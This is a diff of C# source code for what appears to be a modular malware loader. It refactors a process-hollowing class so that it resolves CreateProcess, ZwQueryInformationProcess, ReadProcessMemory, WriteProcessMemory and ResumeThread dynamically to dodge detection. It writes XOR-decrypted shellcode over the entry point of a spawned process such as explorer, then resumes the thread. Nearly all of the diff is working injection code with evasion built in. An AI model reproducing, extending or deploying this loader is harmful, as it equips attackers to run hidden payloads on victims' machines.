@@ -3,34 +3,35 @@
 using System;
 using System.Runtime.InteropServices;
 using System.Diagnostics;
+using System.Collections.Generic;
 
 namespace Injection
 {
-    class ProgramProcessHollow
+    class ProgramProcessHollow : IInjectionStrategy
     {
 
-        [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Ansi)]
-        static extern bool CreateProcess(string lpApplicationName, string lpCommandLine, 
-        IntPtr lpProcessAttributes, IntPtr lpThreadAttributes, bool bInheritHandles, 
-        uint dwCreationFlags, IntPtr lpEnvironment, string lpCurrentDirectory, 
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate bool CreateProcessDelegate(string lpApplicationName, string lpCommandLine,
+        IntPtr lpProcessAttributes, IntPtr lpThreadAttributes, bool bInheritHandles,
+            uint dwCreationFlags, IntPtr lpEnvironment, string lpCurrentDirectory,
             [In] ref STARTUPINFO lpStartupInfo, out PROCESS_INFORMATION lpProcessInformation);
 
-        [DllImport("kernel32.dll", SetLastError = true)]
-        static extern bool ReadProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, [Out] byte[] lpBuffer, int dwSize, out IntPtr lpNumberOfBytesRead);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate bool ReadProcessMemoryDelegate(IntPtr hProcess, IntPtr lpBaseAddress, [Out] byte[] lpBuffer, int dwSize, out IntPtr lpNumberOfBytesRead);
 
-        [DllImport("ntdll.dll", CallingConvention = CallingConvention.StdCall)]
-        private static extern int ZwQueryInformationProcess(IntPtr hProcess, 
-        int procInformationClass, ref PROCESS_BASIC_INFORMATION procInformation, 
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate int ZwQueryInformationProcessDelegate(IntPtr hProcess,
+        int procInformationClass, ref PROCESS_BASIC_INFORMATION procInformation,
         uint ProcInfoLen, ref uint retlen);
 
-        [DllImport("kernel32.dll")]
-        static extern bool WriteProcessMemory(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, Int32 nSize, out IntPtr lpNumberOfBytesWritten);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate bool WriteProcessMemoryDelegate(IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer, Int32 nSize, out IntPtr lpNumberOfBytesWritten);
 
-        [DllImport("kernel32.dll", SetLastError = true)]
-        private static extern uint ResumeThread(IntPtr hThread);
+        [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+        public delegate uint ResumeThreadDelegate(IntPtr hThread);
 
         [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Ansi)]
-        struct STARTUPINFO
+        public struct STARTUPINFO
         {
             public Int32 cb;
             public IntPtr lpReserved;
@@ -53,7 +54,7 @@ namespace Injection
         }
 
         [StructLayout(LayoutKind.Sequential)]
-        internal struct PROCESS_INFORMATION
+        public struct PROCESS_INFORMATION
         {
             public IntPtr hProcess;
             public IntPtr hThread;
@@ -62,7 +63,7 @@ namespace Injection
         }
 
         [StructLayout(LayoutKind.Sequential)]
-        internal struct PROCESS_BASIC_INFORMATION
+        public struct PROCESS_BASIC_INFORMATION
         {
             public IntPtr Reserved1;
             public IntPtr PebAddress;
@@ -72,8 +73,51 @@ namespace Injection
             public IntPtr MoreReserved;
         }
 
-        public static void run()
+        private byte[] payload;
+
+        public void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
+            this.payload = CustomDecoder.DecryptRollingXORMultiSeed(encryptedPayload.shellcode, encryptedPayload.ivSeed);
+        }
+        private string processName = "explorer";
+
+        public void SetProcessName(string processName)
+        {
+            this.processName = processName;
+        }
+        public void SetDownloadUrl(string downloadUrl)
+        {
+            // This method is required by the IInjectionStrategy interface but is not used in this class.
+        }
+        public void SetPayloadName(string payloadName)
+        {
+            // This method is required by the IInjectionStrategy interface but is not used in this class.
+        }
+        public void SetPayloadType(string payloadType)
+        {
+            // This method is required by the IInjectionStrategy interface but is not used in this class.
+        }
+
+        public void SetPayloadReflectionString(string payloadReflectionString)
+        {
+            // This method is required by the IInjectionStrategy interface but is not used in this class.
+        }
+        public void run()
+        {
+            IntPtr pCreateProcess = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "CreateProcessA");
+            CreateProcessDelegate CreateProcess = (CreateProcessDelegate)Marshal.GetDelegateForFunctionPointer(pCreateProcess, typeof(CreateProcessDelegate));
+
+            IntPtr pZwQueryInformationProcess = CoreDInvoke.GetNativeFunctionPointer("ntdll.dll", "ZwQueryInformationProcess");
+            ZwQueryInformationProcessDelegate ZwQueryInformationProcess = (ZwQueryInformationProcessDelegate)Marshal.GetDelegateForFunctionPointer(pZwQueryInformationProcess, typeof(ZwQueryInformationProcessDelegate));
+
+            IntPtr pReadProcessMemory = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "ReadProcessMemory");
+            ReadProcessMemoryDelegate ReadProcessMemory = (ReadProcessMemoryDelegate)Marshal.GetDelegateForFunctionPointer(pReadProcessMemory, typeof(ReadProcessMemoryDelegate));
+
+            IntPtr pWriteProcessMemory = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "WriteProcessMemory");
+            WriteProcessMemoryDelegate WriteProcessMemory = (WriteProcessMemoryDelegate)Marshal.GetDelegateForFunctionPointer(pWriteProcessMemory, typeof(WriteProcessMemoryDelegate));
+
+            IntPtr pResumeThread = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "ResumeThread");
+            ResumeThreadDelegate ResumeThread = (ResumeThreadDelegate)Marshal.GetDelegateForFunctionPointer(pResumeThread, typeof(ResumeThreadDelegate));
 
             STARTUPINFO si = new STARTUPINFO();
             PROCESS_INFORMATION pi = new PROCESS_INFORMATION();
@@ -105,10 +149,7 @@ namespace Injection
 
             IntPtr addressOfEntryPoint = (IntPtr)(entrypoint_rva + (UInt64)svchostBase);
 
-            {payload}
-            CustomDecoder.DecryptRollingXORMultiSeed(buf);
-
-            WriteProcessMemory(hProcess, addressOfEntryPoint, buf, buf.Length, out nRead);
+            WriteProcessMemory(hProcess, addressOfEntryPoint, this.payload, this.payload.Length, out nRead);
             
             ResumeThread(pi.hThread);
         }
